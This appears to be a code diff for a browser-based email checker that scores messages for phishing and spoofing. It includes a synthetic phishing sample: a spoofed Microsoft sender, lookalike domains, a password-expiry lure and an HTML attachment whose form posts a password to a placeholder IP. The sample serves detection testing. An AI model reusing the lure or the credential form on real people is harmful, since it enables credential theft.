+      <dt>From</dt><dd>${esc(r.from?.name ? r.from.name + ' ' : '')}<code>${esc(r.from?.addr || 'not found')}</code></dd>
+      ${r.replyTo?.addr ? `<dt>Reply-To</dt><dd><code>${esc(r.replyTo.addr)}</code></dd>` : ''}
+      ${r.retPath?.addr ? `<dt>Return-Path</dt><dd><code>${esc(r.retPath.addr)}</code></dd>` : ''}
+      <dt>Subject</dt><dd>${esc(r.subject || '(none)')}</dd>
+      <dt>Date</dt><dd>${esc(r.date || '(none)')}</dd>
+    </dl></div>`;
+    const dk = r.dkims[0];
+    html += `<div class="card"><h2>Authentication</h2><div class="auth">
+      ${tile('SPF', r.spf, r.spf?.['smtp.mailfrom'] || '')}
+      ${tile('DKIM', dk, dk?.['header.d'] || '')}
+      ${tile('DMARC', r.dmarc, r.dmarc?.['header.from'] || '')}
+      ${r.compauth ? tile('Composite', r.compauth, r.compauth.reason ? 'reason ' + r.compauth.reason : '') : ''}
+    </div><p class="note">${r.AR ? 'From the topmost ' + esc(r.arSource) + (r.AR.serv && r.AR.serv.includes(',') ? ' headers' : ' header') + (r.AR.serv ? ', stamped by <code>' + esc(r.AR.serv) + '</code>. Confirm this is your own mail server.' : '.') : 'No authentication results header found.'}</p></div>`;
+  }
+
+  html += `<div class="card"><h2>Findings</h2><ul class="find">${F.map(f => `<li class="${f.sev}"><span class="ic" aria-hidden="true">${ICON[f.sev]}</span><div><b>${esc(f.title)}</b><span>${esc(f.detail)}</span></div></li>`).join('')}</ul></div>`;
+
+  html += `<div class="card"><h2>How the ${esc(pct(P.p))} was worked out</h2><p class="note">A heuristic estimate, not a trained model. Each signal moves the odds up or down from a starting point${r.mode === 'address' ? ' of about 12%' : ' of about 23%'}. Treat it as a guide to how strong the evidence is.</p><div class="contrib">${P.used.map(([t,w]) => `<div class="cb"><span>${esc(t)}</span><div class="ct"><i class="${w>0?'up':'dn'}" style="width:${Math.min(100, Math.abs(w)/3*100)}%"></i></div><b class="${w>0?'up':'dn'}">${w>0?'+':'−'}${Math.abs(w).toFixed(1)}</b></div>`).join('') || '<p class="note">No weighted signals.</p>'}</div></div>`;
+  if (r.links?.length){
+    html += `<div class="card"><h2>Links (${r.links.length})</h2><p class="note">Shown as text only, never clickable.</p><div class="scroll"><table class="stack"><thead><tr><th>Goes to</th><th>Shown as</th><th>Flags</th></tr></thead><tbody>${r.links.map(l => `<tr><td><code>${esc(l.host)}</code><br><small class="note">${esc(l.url.length > 120 ? l.url.slice(0,120) + '…' : l.url)}</small>${l.wrapped ? `<br><small class="note">unwrapped from ${esc(l.wrapped)}</small>` : ''}</td><td>${esc(l.text ? (l.text.length > 80 ? l.text.slice(0,80) + '…' : l.text) : '(plain text)')}</td><td>${l.flags.length ? l.flags.map(f => `<span class="pill p-${f[0]}">${esc(f[1])}</span>`).join('') : '<span class="note">none</span>'}</td></tr>`).join('')}</tbody></table></div></div>`;
+  }
+  if (r.att?.length){
+    html += `<div class="card"><h2>Attachments (${r.att.length})</h2><div class="scroll"><table class="stack"><thead><tr><th>Name</th><th>Type</th><th>Size</th><th>Risk</th></tr></thead><tbody>${r.att.map(a => `<tr><td><code>${esc(a.name)}</code></td><td>${esc(a.type)}</td><td>${Math.max(1,Math.round(a.size/1024))} KB</td><td><span class="pill p-${a.sev}">${a.sev==='bad'?'high'+(a.why?': '+esc(a.why):''):a.sev==='warn'?'medium':'low'}</span></td></tr>`).join('')}</tbody></table></div></div>`;
+  }
+  if (r.hops?.length){
+    const max = Math.max(1, ...r.hops.map(x => x.delay > 0 ? x.delay : 0));
+    html += `<div class="card"><h2>Delivery route (${r.hops.length} hops, first at top)</h2><div class="hops">${r.hops.map((x,i) => `<div class="hop"><span class="n">${i+1}</span><div><code>${esc(x.from || '?')}</code> ${x.ip ? `<span class="note">[${esc(x.ip)}]</span>` : ''} → <code>${esc(x.by || '?')}</code><div class="bar" style="width:${x.delay > 0 ? Math.max(1, x.delay/max*100) : 0}%"></div></div><span class="d">${esc(fmtDelay(x.delay))}</span></div>`).join('')}</div></div>`;
+  }
+  html += `<div class="row"><button id="copy">Copy report</button><span class="note" id="copied" role="status"></span></div>`;
+  out.innerHTML = html;
+  $('copy').addEventListener('click', copyReport);
+  if (window.innerWidth < 1000) out.scrollIntoView({block:'start'});
+}
+function copyReport(){
+  const r = LAST; if (!r) return;
+  const [, head] = verdict(r);
+  const lines = ['Email check: ' + head + ' (phishing or spoofing likelihood ' + pct(probability(r).p) + ', heuristic)'];
+  if (r.mode === 'message'){
+    if (r.from) lines.push('From: ' + r.from.raw);
+    if (r.subject) lines.push('Subject: ' + r.subject);
+    lines.push('SPF: ' + (r.spf?.result||'n/a') + '  DKIM: ' + (r.dkims[0]?.result||'n/a') + '  DMARC: ' + (r.dmarc?.result||'n/a'));
+  } else lines.push('Address: ' + r.addr);
+  const R = reasons(r), [vc] = verdict(r);
+  lines.push('', 'Why:'); (vc === 'ok' ? R.forIt : R.against).slice(0,6).forEach(t => lines.push('- ' + t));
+  lines.push('', 'Detail:');
+  [...r.F].sort((a,b) => ORDER[a.sev]-ORDER[b.sev]).forEach(f => lines.push('[' + f.sev.toUpperCase() + '] ' + f.title + ': ' + f.detail));
+  if (r.links?.length){ lines.push('', 'Links:'); r.links.forEach(l => lines.push('- ' + l.host + (l.flags.length ? ' (' + l.flags.map(f => f[1]).join('; ') + ')' : ''))); }
+  navigator.clipboard.writeText(lines.join('\n')).then(() => { $('copied').textContent = 'Copied'; }, () => { $('copied').textContent = 'Copy was blocked by the browser'; });
+}
+
+/* ---------- samples (synthetic, RFC 5737 / 2606 style) ---------- */
+function b64(s){ return btoa(unescape(encodeURIComponent(s))).replace(/(.{76})/g,'$1\n'); }
+const SAMPLE_BAD = [
+'Received: from SY4PR01MB0001.ausprd01.prod.outlook.com (2603:10c6:10:1::1) by ME3PR01MB0002.ausprd01.prod.outlook.com with HTTPS; Fri, 18 Dec 2026 23:14:09 +0000',
+'Received: from mail.cheap-hosting.xyz (203.0.113.45) by SY4PEPF0000.mail.protection.outlook.com (10.167.241.1) with Microsoft SMTP Server; Fri, 18 Dec 2026 23:14:05 +0000',
+'Received: from [198.51.100.23] (unknown [198.51.100.23]) by mail.cheap-hosting.xyz (Postfix) with ESMTPA id 4F2A1; Fri, 18 Dec 2026 23:13:58 +0000',
+'Authentication-Results: spf=softfail (sender IP is 203.0.113.45) smtp.mailfrom=cheap-hosting.xyz; dkim=none (message not signed) header.d=none;dmarc=fail action=quarantine header.from=micros0ft-support.com;compauth=fail reason=601',
+'Received-SPF: SoftFail (protection.outlook.com: domain of transitioning cheap-hosting.xyz discourages use of 203.0.113.45 as permitted sender)',
+'Return-Path: bounce@cheap-hosting.xyz',
+'From: "Microsoft 365 Security <security@microsoft.com>" <security@micros0ft-support.com>',
+'Reply-To: helpdesk.verify2026@gmail.com',
+'To: staff@example.org',
+'Subject: =?UTF-8?B?' + btoa('Action required: your password expires within 24 hours') + '?=',
+'Date: Fri, 18 Dec 2026 23:13:55 +0000',
+'Message-ID: <a1b2c3@mail.cheap-hosting.xyz>',
+'X-MS-Exchange-Organization-SCL: 6',
+'X-Forefront-Antispam-Report: CIP:203.0.113.45;CTRY:;LANG:en;SCL:6;SRV:;IPV:NLI;SFV:SPM;H:mail.cheap-hosting.xyz;CAT:PHSH;SFS:;DIR:INB;',
+'MIME-Version: 1.0',
+'Content-Type: multipart/mixed; boundary="XYZ123"',
+'',
+'--XYZ123',
+'Content-Type: text/html; charset="utf-8"',
+'Content-Transfer-Encoding: quoted-printable',
+'',
+'<p>Dear user,</p><p>Unusual sign-in activity was detected. Your mailbox will be suspended unless you verify your account immediately.</p>',
+'<p><a href=3D"http://203.0.113.45/o365/login.php">https://login.microsoftonline.com</a></p>',
+'<p>Or use <a href=3D"https://bit.ly/3xAmpl3">this secure link</a>. Review your document: <a href=3D"https://rnicrosoft.com/docs">Shared file</a></p>',
+'',
+'--XYZ123',
+'Content-Type: text/html; name="Invoice_Dec.pdf.html"',
+'Content-Disposition: attachment; filename="Invoice_Dec.pdf.html"',
+'Content-Transfer-Encoding: base64',
+'',
+b64('<html><body><form action="http://203.0.113.45/p.php"><input type="password" name="p"></form></body></html>'),
+'--XYZ123--',''].join('\n');
+
+const SAMPLE_OK = [
+'Received: from ME3PR01MB0009.ausprd01.prod.outlook.com (2603:10c6:220:1::9) by ME3PR01MB0002.ausprd01.prod.outlook.com with HTTPS; Thu, 17 Dec 2026 02:01:12 +0000',
+'Received: from mx.contoso.com (192.0.2.10) by ME3PEPF0000.mail.protection.outlook.com (10.167.241.2) with Microsoft SMTP Server; Thu, 17 Dec 2026 02:01:10 +0000',
+'Authentication-Results: spf=pass (sender IP is 192.0.2.10) smtp.mailfrom=contoso.com; dkim=pass (signature was verified) header.d=contoso.com;dmarc=pass action=none header.from=contoso.com;compauth=pass reason=100',
+'Received-SPF: Pass (protection.outlook.com: domain of contoso.com designates 192.0.2.10 as permitted sender)',
+'DKIM-Signature: v=1; a=rsa-sha256; d=contoso.com; s=selector1; h=from:to:subject:date; bh=abc; b=def',
+'Return-Path: alex.chen@contoso.com',
+'From: Alex Chen <alex.chen@contoso.com>',
+'To: you@example.org',
+'Subject: Agenda for Monday workshop',
+'Date: Thu, 17 Dec 2026 02:01:05 +0000',
+'Message-ID: <MEXPR01MB1@contoso.com>',
+'X-MS-Exchange-Organization-SCL: 1',
+'X-Forefront-Antispam-Report: CIP:192.0.2.10;CTRY:AU;LANG:en;SCL:1;SRV:;IPV:NLI;SFV:NSPM;H:mx.contoso.com;CAT:NONE;DIR:INB;',
+'MIME-Version: 1.0',
+'Content-Type: text/plain; charset="utf-8"',
+'',
+'Hi, the agenda for Monday is on our intranet: https://intranet.contoso.com/workshop',
+'See you there, Alex',''].join('\n');
+
+/* ---------- wiring ---------- */
+let LOADED = null;
+const run = () => render(analyse(LOADED || $('src').value));
+$('go').addEventListener('click', run);
+$('clr').addEventListener('click', () => { $('src').value = ''; LAST = null; LOADED = null; $('out').innerHTML = '<div class="card empty"><h2>Cleared</h2><p>Nothing is kept. Paste another email to check it.</p></div>'; $('src').focus(); });
+$('s1').addEventListener('click', () => { LOADED = null; $('src').value = SAMPLE_BAD; run(); });
+$('s2').addEventListener('click', () => { LOADED = null; $('src').value = SAMPLE_OK; run(); });
+$('src').addEventListener('input', () => { LOADED = null; });
+$('src').addEventListener('paste', () => setTimeout(run, 0));
+function readFile(f){
+  if (!f) return;
+  const rd = new FileReader();
+  rd.onload = () => {
+    const u = new Uint8Array(rd.result);
+    if (u[0] === 0xD0 && u[1] === 0xCF && u[2] === 0x11 && u[3] === 0xE0){
+      try {
+        const m = msgToMime(rd.result);
+        LOADED = m.raw;
+        $('src').value = m.headerText + '\n\n[Loaded from ' + f.name + '. The message body' + (m.nAtt ? ' and ' + m.nAtt + ' attachment' + (m.nAtt > 1 ? 's are' : ' is') : ' is') + ' analysed but not shown here. Typing in this box switches back to analysing the text.]';
+        run();
+      } catch (e) { LOADED = null; $('out').innerHTML = '<div class="card"><h2>Could not read that file</h2><p>' + esc(e.message || e) + '</p></div>'; }
+    } else { LOADED = null; $('src').value = new TextDecoder('utf-8').decode(u); run(); }
+  };
+  rd.readAsArrayBuffer(f);
+}
+$('file').addEventListener('change', e => { readFile(e.target.files[0]); e.target.value = ''; });
+const ta = $('src');
+ta.addEventListener('dragover', e => { e.preventDefault(); ta.classList.add('drag'); });
+ta.addEventListener('dragleave', () => ta.classList.remove('drag'));
+ta.addEventListener('drop', e => {
+  ta.classList.remove('drag');
+  if (e.dataTransfer.files.length){ e.preventDefault(); readFile(e.dataTransfer.files[0]); return; }
+  const t = e.dataTransfer.getData('text/plain') || e.dataTransfer.getData('text/uri-list') || '';
+  if (!looksLikeHeaders(t.replace(/\r\n?/g,'\n'))){
+    e.preventDefault();
+    $('out').innerHTML = '<div class="card"><h2>The mail app did not hand over the email</h2><p>Dragging straight from Apple Mail (and some other apps) only passes a link, not the message. Instead do one of these:</p><ul><li>Drag the email to your Desktop first, then drag that .eml file here.</li><li>Or in Apple Mail choose View, Message, Raw Source (Option + Command + U), press Command + A then Command + C, and paste here.</li></ul></div>';
+  }
+});
+$('tsave').addEventListener('click', () => { store.set('emailcheck.trusted', $('trusted').value); loadTrusted(); if (LAST) run(); });
+$('treset').addEventListener('click', () => { store.set('emailcheck.trusted', DEFAULT_TRUSTED.join('\n')); loadTrusted(); if (LAST) run(); });
+loadTrusted();
+window.__emailcheck = {analyse, msgToMime, probability, SAMPLE_BAD, SAMPLE_OK};
+}
+</script>
+</body>
+</html>
